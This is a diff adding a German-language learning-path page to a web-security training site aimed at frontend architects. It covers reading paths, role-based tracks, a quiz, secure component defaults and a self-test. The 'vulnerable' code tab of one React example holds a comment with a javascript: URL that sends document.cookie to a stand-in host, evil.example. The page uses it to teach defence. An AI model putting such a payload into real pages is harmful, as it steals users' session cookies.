@@ -1,0 +1,291 @@
+---
+slug: de/start/learning-path
+title: Lernpfad – schnell auf den aktuellen Stand kommen
+description: So nutzt du SecAtlas – drei Lesepfade (15 Minuten, 1 Tag, 4 Wochen), das Security-Mindset für Frontend-Architekt:innen und ein Selbsttest.
+sidebar:
+  order: 1
+  label: Lernpfad
+---
+
+{% pagemeta audience="Frontend-Architekt:innen, Senior-Entwickler:innen" time="10 min" level="Einsteiger" /%}
+
+SecAtlas ist für genau eine Situation gebaut: *Security gehört jetzt zu deinem Arbeitsalltag und du brauchst schnell belastbares Wissen*.
+Wähle unten einen Pfad, folge den Links der Reihe nach und nutze die [Kurzreferenz](/de/start/quick-reference/) als täglichen Spickzettel.
+
+{% aside type="tip" title="TL;DR" %}
+- **Keine Zeit?** Lies die [Kurzreferenz](/de/start/quick-reference/) – eine dichte Seite mit Links zu jeder Vertiefung.
+- **Ein Tag?** Der *1-Tages-Crashkurs* unten bietet einen breiten Einstieg.
+- **Richtig tief?** Der *4-Wochen*-Pfad ergänzt Labs und wendet alles auf deine eigene Codebasis an.
+- **Erst das Mindset:** Der Browser ist angreiferkontrolliert – jede Sicherheitsentscheidung muss auf dem Server durchgesetzt werden.
+- Mach am Ende den [Selbsttest](#selbsttest-20-fragen), um deine Lücken zu finden.
+{% /aside %}
+
+## So nutzt du SecAtlas
+
+Jede Themenseite folgt derselben Struktur – so kannst du schnell überfliegen und direkt springen:
+
+| Block | Was du bekommst | Wofür du ihn nutzt |
+| --- | --- | --- |
+| **Meta-Leiste** | Zielgruppe, Lesezeit, Level | Entscheiden, ob du jetzt oder später liest |
+| **TL;DR** | 3–5 Stichpunkte | 30-Sekunden-Auffrischung vor einem Meeting oder Review |
+| **So funktioniert es** | Mermaid-Diagramme (oft Angriffsabläufe) | Den Weg des Angreifers verstehen |
+| **So entsteht es im Code** | Tabs ❌ Verwundbar vs. ✅ Sicherer | Code-Reviews – die Tabs bleiben auf der ganzen Seite synchron |
+| **Präventions-Checkliste** | Umsetzbare Stichpunkte | Definition of Done, PR-Templates, ADRs |
+| **Testen / Erkennen** | Manuelle Checks und Tools | Fixes verifizieren, Security-Tests planen |
+| **Mapping** | CWE, OWASP Top 10:2025, CIA-Säule, typische Schwere | Tickets, Risikobewertungen, Audit-Berichte |
+| **Referenzen** | OWASP, MDN, NIST, BSI, PortSwigger, RFCs | Zur maßgeblichen Quelle gehen |
+
+Die Schwere wird als Pill angezeigt – {% severity level="critical" /%} {% severity level="high" /%} {% severity level="medium" /%} {% severity level="low" /%} {% severity level="info" /%} – und folgt den CVSS-v4.0-Bereichen aus der [Kurzreferenz](/de/start/quick-reference/#8-schweregrade-cvss-v40).
+Nutze die Suche in der oberen Leiste (Strg/⌘ + K) und den Sprachumschalter, um jede Seite auch auf Englisch zu lesen.
+
+## Wähle deinen Pfad
+
+{% cardgrid %}
+{% card title="15-Minuten-Auffrischung" icon="rocket" %}
+Für die Minuten vor einem Review, einem Incident-Call oder einem Architektur-Meeting.
+
+1. [Kurzreferenz](/de/start/quick-reference/) – alle 12 Tabellen überfliegen
+2. [CIA-Triade](/de/fundamentals/cia-triad/) – *Auf einen Blick* lesen
+3. [OWASP Top 10:2025](/de/risks/owasp-top-10/) – das TL;DR lesen
+4. [Security-Header & CSP](/de/frontend/security-headers-csp/) – Beispiele prüfen und anpassen
+{% /card %}
+
+{% card title="1-Tages-Crashkurs" icon="open-book" %}
+~7 Stunden. Lies TL;DR, Diagramme, Code-Tabs und Checklisten; überspringe die Referenzen.
+
+1. **Vormittag – Grundlagen (1,5 h):** [CIA-Triade](/de/fundamentals/cia-triad/) → [Sicherheitsprinzipien](/de/fundamentals/security-principles/) → [Bedrohungsakteure](/de/fundamentals/threat-actors/) → [Threat Modeling](/de/fundamentals/threat-modeling/)
+2. **Risikolisten (1 h):** [OWASP Top 10:2025](/de/risks/owasp-top-10/) → [OWASP API Top 10](/de/risks/owasp-api-top-10/)
+3. **Frontend (2 h):** [XSS](/de/frontend/xss/) → [CSRF & Cookies](/de/frontend/csrf-and-cookies/) → [Header & CSP](/de/frontend/security-headers-csp/) → [CORS & Cross-Origin](/de/frontend/cors-and-cross-origin/) → [Tokens & Speicher](/de/frontend/tokens-and-client-storage/) → [Supply Chain](/de/frontend/dependency-supply-chain/)
+4. **Backend (1,5 h):** [Injection](/de/backend/injection/) → [Zugriffskontrolle](/de/backend/access-control/) → [Authentifizierung & Sessions](/de/backend/authentication-sessions/) → [SSRF](/de/backend/ssrf/)
+5. **Prozess (1 h):** [Secure SDLC](/de/devsecops/secure-sdlc/) → [Schwachstellenmanagement](/de/devsecops/vulnerability-management/) → [Kurzreferenz](/de/start/quick-reference/)
+{% /card %}
+
+{% card title="4-Wochen-Deep-Dive" icon="star" %}
+~4–5 Stunden pro Woche: alles lesen, Labs machen, auf dein eigenes Produkt anwenden.
+
+1. **Woche 1 – denk wie ein Angreifer:** alle [Grundlagen](/de/fundamentals/cia-triad/), [OWASP Top 10](/de/risks/owasp-top-10/), [API Top 10](/de/risks/owasp-api-top-10/), [CWE Top 25](/de/risks/cwe-top-25/), [LLM Top 10](/de/risks/owasp-llm-top-10/). *Praxis:* ein Feature mit STRIDE modellieren.
+2. **Woche 2 – der Browser:** alle sechs [Frontend](/de/frontend/xss/)-Seiten. *Praxis:* passende PortSwigger-Labs, deine Header und DOM-Sinks auditieren.
+3. **Woche 3 – der Server:** alle sieben [Backend](/de/backend/injection/)-Seiten. *Praxis:* OWASP Juice Shop, eine API auf BOLA/IDOR prüfen.
+4. **Woche 4 – Netzwerk, Pipeline, Referenz:** [Netzwerk-Grundlagen](/de/network/network-fundamentals/) → [Netzwerkangriffe](/de/network/network-attacks/) → [Netzwerkverteidigung](/de/network/network-defense/) → [Secure SDLC](/de/devsecops/secure-sdlc/) → [Schwachstellenmanagement](/de/devsecops/vulnerability-management/) → [Schwachstellendatenbanken](/de/reference/vulnerability-databases/) → [Standards & Regulierung](/de/reference/standards-and-regulations/) → [Glossar](/de/reference/glossary/) → [Lernressourcen](/de/reference/learning-resources/). *Praxis:* SAST, SCA und Secret-Scanning in die CI einbauen.
+{% /card %}
+{% /cardgrid %}
+
+## Fokussierte praktische Lernpfade
+
+Wähle einen Pfad für einen bestimmten Umsetzungsbereich. Jeder Pfad verweist auf kanonische Fachartikel und ergänzt praktische Schritte, Übungen und Verifikationshinweise.
+
+{% cardgrid %}
+{% linkcard title="Cybersecurity-Grundlagen" href="/de/learning-paths/cybersecurity-fundamentals/" description="Ein System erfassen, Bedrohungen bewerten und Kontrollen prüfen." /%}
+{% linkcard title="Sicheres Frontend" href="/de/learning-paths/secure-frontend/" description="Browsersicherheit, sichere Datenverarbeitung und gezielte Tests anwenden." /%}
+{% linkcard title="Sicheres Backend" href="/de/learning-paths/secure-backend/" description="APIs, Identitäten, Datenzugriff, Secrets und Dienstgrenzen schützen." /%}
+{% linkcard title="Netzwerksicherheit" href="/de/learning-paths/network-security/" description="Netzwerkgrenzen, Expositionsreduktion und defensive Prüfung entwerfen." /%}
+{% linkcard title="DevSecOps" href="/de/learning-paths/devsecops/" description="Verantwortete, nutzbare Sicherheitsprüfungen in die Auslieferung integrieren." /%}
+{% linkcard title="Anwendungssicherheit" href="/de/learning-paths/application-security/" description="Anforderungen, Entwurf, Umsetzung, Tests und Betrieb verbinden." /%}
+{% linkcard title="Cloud-Sicherheit" href="/de/learning-paths/cloud-security/" description="Geteilte Verantwortung, Identitäten, Konfiguration und Wiederherstellung anwenden." /%}
+{% /cardgrid %}
+
+## Rollenbasierte Lernpfade
+
+Die Schätzungen umfassen Lesen und Nachdenken, aber kein produktives Security-Review. Wenn dir Begriffe fehlen, beginne mit der [CIA-Triade](/de/fundamentals/cia-triad/). Übe nur in isolierten Labs oder auf Systemen, für die du eine ausdrückliche Testerlaubnis hast.
+
+### Entwicklung · etwa 3–4 Stunden
+
+**Zielgruppe und Voraussetzung:** Frontend-, Backend- und Full-Stack-Entwickler:innen mit Grundlagen der Webprogrammierung. **Lernziel:** Unsichere Datenflüsse erkennen und serverseitige Kontrollen überprüfen.
+
+1. [Sicherheitsprinzipien](/de/fundamentals/security-principles/) → [Injection und Eingaben](/de/backend/injection/) → [XSS und Ausgabe-Encoding](/de/frontend/xss/).
+2. [Authentifizierung](/de/backend/authentication-sessions/) → [Autorisierung](/de/backend/access-control/) → [Browser-Schutz](/de/frontend/security-headers-csp/) → [API-Risiken](/de/risks/owasp-api-top-10/).
+3. [Supply Chain](/de/frontend/dependency-supply-chain/) → [Sichere Entwicklung und Tests](/de/devsecops/secure-sdlc/) → [isolierte Textausgabe-Übung](/de/practice/frontend/).
+
+**Ergebnis:** Erkläre Eingabe, Sink, serverseitige Berechtigungsprüfung und Verifikationstest für ein Beispielfeature.
+
+### Architektur · etwa 3–4 Stunden
+
+**Zielgruppe und Voraussetzung:** Architekt:innen und technische Leads mit Kenntnissen der Webarchitektur. **Lernziel:** Vertrauensgrenzen erkennen und Schutzschichten begründen.
+
+1. [Sicherheitsprinzipien](/de/fundamentals/security-principles/) → [Threat Modeling und Datenflüsse](/de/fundamentals/threat-modeling/).
+2. [Authentifizierung](/de/backend/authentication-sessions/) → [Zugriffskontrolle](/de/backend/access-control/) → [API-Risiken](/de/risks/owasp-api-top-10/).
+3. [Netzwerkgrundlagen](/de/network/network-fundamentals/) → [Netzwerkverteidigung](/de/network/network-defense/) → [Risiko- und Schwachstellenmanagement](/de/devsecops/vulnerability-management/).
+
+**Ergebnis:** Zeichne einen Beispieldatenfluss mit Vertrauensgrenzen und dokumentiere eine Sicherheitsentscheidung mit Abwägungen und Verifikationsplan.
+
+### Security Champion · etwa 3 Stunden
+
+**Zielgruppe und Voraussetzung:** Entwickelnde oder Teammitglieder, die Security koordinieren; Grundkenntnisse des Entwicklungsprozesses helfen. **Lernziel:** Bedrohungsdiskussionen moderieren und Findings richtig weiterleiten.
+
+1. [CIA-Triade](/de/fundamentals/cia-triad/) → [OWASP-Risiken](/de/risks/owasp-top-10/) → [Threat-Modeling-Workshop](/de/fundamentals/threat-modeling/).
+2. [Sichere Entwicklung und Tests](/de/devsecops/secure-sdlc/) → [Schwachstellen-Triage](/de/devsecops/vulnerability-management/) → [Incident-Eskalation](/de/devsecops/incident-response/).
+
+**Ergebnis:** Erstelle ein Beispiel-Finding mit Auswirkung, verantwortlicher Person, Gegenmaßnahme und Eskalationsweg; es ersetzt keine Unternehmensvorgabe.
+
+### Betrieb / Security Operations · etwa 3–4 Stunden
+
+**Zielgruppe und Voraussetzung:** Mitarbeitende im Betrieb oder Security Operations mit Netzwerkgrundkenntnissen. **Lernziel:** Netzwerkereignisse, Erkennung, Triage und Reaktion verbinden.
+
+1. [Netzwerkgrundlagen](/de/network/network-fundamentals/) → [Netzwerkverteidigung](/de/network/network-defense/) → [Logging und Monitoring](/de/backend/errors-logging-monitoring/).
+2. [Schwachstellenmanagement und Threat Intelligence](/de/devsecops/vulnerability-management/) → [Incident Response](/de/devsecops/incident-response/) → [ATT&CK und Threat Modeling](/de/fundamentals/threat-modeling/).
+
+**Ergebnis:** Formuliere für einen synthetischen Vorfall eine Erkennungshypothese, benötigte Logquellen und eine Eskalationsentscheidung.
+
+## Themenpfade: vernetzte Systeme und Resilienz
+
+Diese Pfade von Einsteiger- bis Mittelstufe ergänzen die zeit- und rollenbasierten Pfade. Lies die verlinkten Abschnitte der Reihe nach; die Beispiele dienen zum Nachdenken, nicht zum Testen realer Infrastruktur.
+
+### Hybride Bedrohungen und gesellschaftliche Resilienz
+
+1. Beginne mit [Bedrohungsakteuren](/de/fundamentals/threat-actors/) und [Threat Modeling](/de/fundamentals/threat-modeling/), um Motive, Werte und Abhängigkeiten zu erkennen.
+2. Lies [hybride Bedrohungen und Resilienz](/de/fundamentals/hybrid-warfare/): Unterscheide Cyberoperationen und Spionage von Kriegführung und vergleiche Informationsmanipulation und Einflussnahme.
+3. Nutze das Infrastrukturszenario und die Lebenszyklustabelle, um Kaskadeneffekte, Informationsprüfung und öffentlich-private Zusammenarbeit zu betrachten.
+4. Schließe mit [Incident Response](/de/devsecops/incident-response/) ab und entwirf einen Tabletop-Eskalations- und Kommunikationsplan für das fiktive Szenario.
+
+### IoT und vernetzte Systeme
+
+1. Wiederhole die [Netzwerkgrundlagen](/de/network/network-fundamentals/) und lies dann die Abschnitte zu Architektur und Angriffsfläche der [IoT-Sicherheit](/de/network/iot-security/).
+2. Untersuche Geräteidentität, Authentifizierung, sichere Kommunikation, Firmware-Integrität und Updates in der Tabelle zu Angriffsflächen.
+3. Lies zu Segmentierung und Monitoring in der [Netzwerkverteidigung](/de/network/network-defense/) und anschließend die IIoT- und OT-Hinweise im IoT-Artikel.
+4. Verfolge den IoT-Lebenszyklus von Beschaffung bis Außerbetriebnahme und plane mit dem [Schwachstellenmanagement](/de/devsecops/vulnerability-management/) die Prüfung von Meldungen, Patches und Ersatz.
+
+## Wissenscheck
+
+Wähle eine Antwort, um die Erklärung anzuzeigen. Antworten werden weder gespeichert noch übertragen.
+
+**1. Ein Profilname soll als reiner Text angezeigt werden. Welcher Ansatz ist geeignet?**
+
+{% knowledge-answer choice="A. Den Namen mit innerHTML einfügen." %}
+**Nicht richtig.** Dadurch wird der Wert als HTML interpretiert und kann XSS ermöglichen.
+{% /knowledge-answer %}
+{% knowledge-answer choice="B. Den Namen textContent zuweisen." %}
+**Richtig.** In einem normalen Textelement zeigt `textContent` den Wert als Text statt ihn als Markup zu interpretieren.
+{% /knowledge-answer %}
+
+**2. Eine angemeldete Person ändert eine Objekt-ID im API-Request. Was schützt ein fremdes Objekt?**
+
+{% knowledge-answer choice="A. Den Link in der Oberfläche ausblenden." %}
+**Nicht richtig.** Requests lassen sich auch direkt ohne Oberfläche senden.
+{% /knowledge-answer %}
+{% knowledge-answer choice="B. Objektberechtigungen auf dem Server durchsetzen." %}
+**Richtig.** Jeder Request muss anhand der Berechtigungen und des Zielobjekts geprüft werden.
+{% /knowledge-answer %}
+
+**Zusammenfassung:** Behandle fremde Eingaben als Daten und prüfe die Berechtigung für jedes Objekt auf dem Server. Weiter mit der [Frontend-Übung](/de/practice/frontend/) und [Zugriffskontrolle](/de/backend/access-control/).
+
+## Roadmap
+
+Jede Etappe baut auf der vorherigen auf: Die Grundlagen liefern das Vokabular, die Risikolisten zeigen, was am meisten zählt, und die technischen Bereiche zeigen, wo es im echten Code bricht.
+
+```mermaid
+flowchart TB
+    F["1 · Grundlagen<br/><small>CIA, Prinzipien, Bedrohungsakteure, Threat Modeling</small>"]
+    R["2 · Top-Risikolisten<br/><small>OWASP Top 10, API Top 10, CWE Top 25, LLM Top 10</small>"]
+    FE["3 · Frontend<br/><small>XSS, CSRF, CSP, CORS, Tokens, Supply Chain</small>"]
+    BE["4 · Backend<br/><small>Injection, Zugriffskontrolle, Auth, SSRF, Dateien, Krypto, Logging</small>"]
+    N["5 · Netzwerk<br/><small>TCP/IP, TLS, Angriffe, Verteidigung</small>"]
+    D["6 · DevSecOps<br/><small>Secure SDLC, Schwachstellenmanagement</small>"]
+    REF["7 · Referenz<br/><small>Schwachstellen-DBs, Standards, Glossar, Labs</small>"]
+    Q[["Kurzreferenz<br/><small>täglicher Spickzettel</small>"]]
+    F --> R --> FE --> BE --> N --> D --> REF
+    Q -. "jederzeit auffrischen" .-> F
+    Q -.-> FE
+    Q -.-> BE
+```
+
+## Das Security-Mindset für Frontend-Architekt:innen
+
+Security ist weniger eine Liste von Regeln als eine Art, auf ein System zu blicken. Diese sechs Gewohnheiten unterscheiden sicherheitsbewusste Architekt:innen.
+
+| Gewohnheit | Was das in der Praxis bedeutet |
+| --- | --- |
+| **Denk wie ein Angreifer** | Frag bei jedem Feature: *Was ist hier am wertvollsten, und wie lässt es sich am billigsten stehlen, ändern oder blockieren?* Nutze [Threat Modeling](/de/fundamentals/threat-modeling/) (STRIDE), um das systematisch zu machen. |
+| **Trau niemals dem Client** | Versteckte Buttons, deaktivierte Felder, Route Guards und clientseitige Validierung sind UX, keine Security. Autorisierung und Validierung entscheidet der Server ([Zugriffskontrolle](/de/backend/access-control/)). |
+| **Jede Eingabe ist feindlich, bis sie validiert ist** | URL-Parameter, `postMessage`-Daten, Header, Cookies, Dateien, Webhooks, LLM-Ausgaben und *deine eigenen API-Antworten*, wenn sie als HTML gerendert werden. Bei der Eingabe validieren, bei der Ausgabe encodieren ([XSS](/de/frontend/xss/), [Injection](/de/backend/injection/)). |
+| **Der Browser ist angreiferkontrolliert** | Nutzer (und Malware, Extensions) können dein Bundle lesen, jeden Request ändern und deine API direkt aufrufen. Keine Secrets im Bundle, keine Sicherheitsentscheidungen in JavaScript ([Tokens & Speicher](/de/frontend/tokens-and-client-storage/)). |
+| **Defense in Depth** | Geh davon aus, dass jede Schicht versagt: Output-Encoding *und* CSP *und* Trusted Types; SameSite-Cookies *und* CSRF-Tokens; Autorisierung *und* Rate Limiting ([Sicherheitsprinzipien](/de/fundamentals/security-principles/)). |
+| **Sichere Defaults im Design-System** | Deine Komponentenbibliothek ist dein größter Security-Hebel – eine sichere Komponente schützt Hunderte Aufrufstellen. Mach den sicheren Weg zum einfachen Weg. |
+
+### Sichere Defaults in deiner Komponentenbibliothek
+
+| Komponente | Sicherer Default | Schützt vor |
+| --- | --- | --- |
+| `Link` | Erlaubt nur `https:`, `http:`, `mailto:`, `tel:` und relative URLs – blockiert `javascript:` und `data:` | DOM-XSS über `href`, [Open Redirects](/de/frontend/cors-and-cross-origin/) |
+| `RichText` / `Markdown` | Sanitisiert mit `setHTML()` (Sanitizer API) oder DOMPurify – kein rohes `innerHTML`-Prop | Stored XSS ([XSS](/de/frontend/xss/)) |
+| `Form` / Data-Client | Sendet CSRF-Token oder Custom Header automatisch, `credentials: 'same-origin'` | [CSRF](/de/frontend/csrf-and-cookies/) |
+| `ExternalScript` / `Embed` | Verlangt SRI-Hash und CSP-Nonce, standardmäßig sandboxed `iframe` | [Supply Chain](/de/frontend/dependency-supply-chain/), Clickjacking |
+| `FileUpload` | Größen- und Typgrenzen in UI *und* Server-Vertrag, keine Vorschau von nicht vertrauenswürdigem SVG/HTML | [Unbeschränkter Upload](/de/backend/files-and-deserialization/) |
+| `Logger` / Analytics | Schwärzt Tokens, E-Mail-Adressen und Query-Strings standardmäßig | Informationsabfluss ([Logging](/de/backend/errors-logging-monitoring/)) |
+
+Beispiel – ein `SafeLink`, den jedes Produktteam gratis bekommt:
+
+{% tabs syncKey="code-example" %}
+{% tabitem label="❌ Verwundbar" %}
+```tsx
+// Profilseite rendert eine vom Nutzer kontrollierte Website-URL
+export function ProfileLink({ user }: { user: { website: string } }) {
+  // website = "javascript:fetch('https://evil.example/?c='+document.cookie)"
+  return <a href={user.website}>Website</a>;
+}
+```
+{% /tabitem %}
+{% tabitem label="✅ Sicherer" %}
+```tsx
+import type { AnchorHTMLAttributes } from 'react';
+
+const SAFE_PROTOCOLS = new Set(['https:', 'http:', 'mailto:', 'tel:']);
+
+export function isSafeHref(href: string): boolean {
+  try {
+    // Relative URLs werden gegen die Dummy-Basis aufgelöst und sind daher erlaubt
+    return SAFE_PROTOCOLS.has(new URL(href, 'https://base.invalid').protocol);
+  } catch {
+    return false; // nicht parsebar → ablehnen
+  }
+}
+
+// Das Design-System exportiert nur SafeLink – Lint-Regeln verbieten rohes <a href={variable}>
+export function SafeLink({ href = '', ...props }: AnchorHTMLAttributes<HTMLAnchorElement>) {
+  return <a {...props} href={isSafeHref(href) ? href : undefined} />;
+}
+```
+{% /tabitem %}
+{% /tabs %}
+
+- Auto-Escaping schützt Text, nicht URL-Schemata: Je nach Framework und Version läuft eine gebundene `javascript:`-URL beim Klick in deinem Origin – mit Zugriff auf das DOM, nicht-`HttpOnly`-Cookies und die Session des Nutzers.
+- Die sicherere Variante nutzt den WHATWG-URL-Parser (denselben wie der Browser), sodass Tricks wie `JaVaScRiPt:` oder eingebettete Tabs/Zeilenumbrüche vor der Prüfung normalisiert werden.
+- Die zentrale Prüfung bedeutet: ein Review, eine Test-Suite und eine Stelle zum Fixen.
+
+## Selbsttest: 20 Fragen
+
+Beantworte ehrlich mit *Ja* oder *Nein*. Jedes *Nein* verlinkt auf die Seite, die die Lücke schließt.
+
+| # | Frage | Hier lernst du es |
+| --- | --- | --- |
+| 1 | Kannst du jeden Bug der/den CIA-Säule(n) zuordnen, die er verletzt? | [CIA-Triade](/de/fundamentals/cia-triad/) |
+| 2 | Kannst du Least Privilege, Defense in Depth und Secure by Default an einem Frontend-Beispiel erklären? | [Sicherheitsprinzipien](/de/fundamentals/security-principles/) |
+| 3 | Hast du mindestens ein Feature per Threat Modeling (z. B. STRIDE) analysiert – inklusive wer es angreifen würde und warum? | [Threat Modeling](/de/fundamentals/threat-modeling/), [Bedrohungsakteure](/de/fundamentals/threat-actors/) |
+| 4 | Kannst du die Kategorien der OWASP Top 10:2025 und die zwei neuen nennen? | [OWASP Top 10](/de/risks/owasp-top-10/) |
+| 5 | Weißt du, was BOLA ist und warum es Platz 1 der API Top 10 ist? | [OWASP API Top 10](/de/risks/owasp-api-top-10/) |
+| 6 | Kennst du jede Stelle, an der deine App in einen gefährlichen DOM-Sink schreibt (`innerHTML`, `dangerouslySetInnerHTML`, `v-html`, `bypassSecurityTrust*`)? | [XSS](/de/frontend/xss/) |
+| 7 | Sind deine Session-Cookies `Secure`, `HttpOnly`, `SameSite` und idealerweise mit `__Host-`-Präfix? | [CSRF & Cookies](/de/frontend/csrf-and-cookies/) |
+| 8 | Sendet deine App eine Nonce- oder Hash-basierte CSP (nicht nur eine Domain-Allowlist)? | [Security-Header & CSP](/de/frontend/security-headers-csp/) |
+| 9 | Ist deine CORS-Konfiguration eine explizite Origin-Allowlist – niemals ein reflektierter `Origin` mit Credentials? | [CORS & Cross-Origin](/de/frontend/cors-and-cross-origin/) |
+| 10 | Kannst du begründen, wo deine SPA Tokens speichert und warum du Authorization Code + PKCE oder ein BFF nutzt? | [Tokens & Client-Speicher](/de/frontend/tokens-and-client-storage/) |
+| 11 | Installiert die CI aus einem Lockfile (`npm ci`) und werden neue Abhängigkeiten reviewt? | [Abhängigkeiten & Supply Chain](/de/frontend/dependency-supply-chain/) |
+| 12 | Sind 100 % der Datenbankabfragen parametrisiert (keine String-Verkettung)? | [Injection](/de/backend/injection/) |
+| 13 | Wird Autorisierung auf dem Server für *jedes* Objekt und jede Funktion durchgesetzt, nicht nur in der UI? | [Zugriffskontrolle](/de/backend/access-control/) |
+| 14 | Werden Passwörter mit Argon2id, scrypt oder bcrypt gehasht – und sind MFA oder Passkeys verfügbar? | [Authentifizierung & Sessions](/de/backend/authentication-sessions/) |
+| 15 | Sind serverseitige Abrufe nutzergelieferter URLs auf eine Allowlist beschränkt, die interne und Metadata-Adressen blockiert? | [SSRF](/de/backend/ssrf/) |
+| 16 | Bleiben Secrets aus Git, Logs und Frontend-Bundles heraus – und kannst du sie schnell rotieren? | [Secrets & Kryptografie](/de/backend/secrets-and-cryptography/) |
+| 17 | Schlagen Fehler sicher fehl (fail closed), ohne Stacktraces preiszugeben, und lösen Security-Events Alarme aus? | [Fehler, Logging & Monitoring](/de/backend/errors-logging-monitoring/) |
+| 18 | Kannst du erklären, wie HSTS einen SSL-Stripping-Man-in-the-Middle stoppt? | [Netzwerkangriffe](/de/network/network-attacks/) |
+| 19 | Laufen SAST, SCA und Secret-Scanning bei jedem Pull Request? | [Secure SDLC](/de/devsecops/secure-sdlc/) |
+| 20 | Priorisierst du Schwachstellen mit CISA KEV und EPSS, nicht nur mit CVSS? | [Schwachstellenmanagement](/de/devsecops/vulnerability-management/) |
+
+**Auswertung:** 0–10 × *Ja* → starte mit dem *1-Tages-Crashkurs*. 11–16 → folge dem *4-Wochen-Deep-Dive*, aber nur für deine *Nein*-Themen. 17–20 → halte die [Kurzreferenz](/de/start/quick-reference/) offen und werde mit den [Lernressourcen](/de/reference/learning-resources/) praktisch.
+
+## Referenzen
+
+- [OWASP Top 10:2025](https://owasp.org/Top10/2025/)
+- [OWASP Cheat Sheet Series](https://cheatsheetseries.owasp.org/)
+- [OWASP Threat Modeling Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Threat_Modeling_Cheat_Sheet.html)
+- [PortSwigger Web Security Academy](https://portswigger.net/web-security) und die [Liste aller Labs](https://portswigger.net/web-security/all-labs)
+- [OWASP Juice Shop](https://owasp.org/www-project-juice-shop/)
+- [OWASP ASVS](https://owasp.org/www-project-application-security-verification-standard/)
+- [DOMPurify](https://github.com/cure53/DOMPurify)
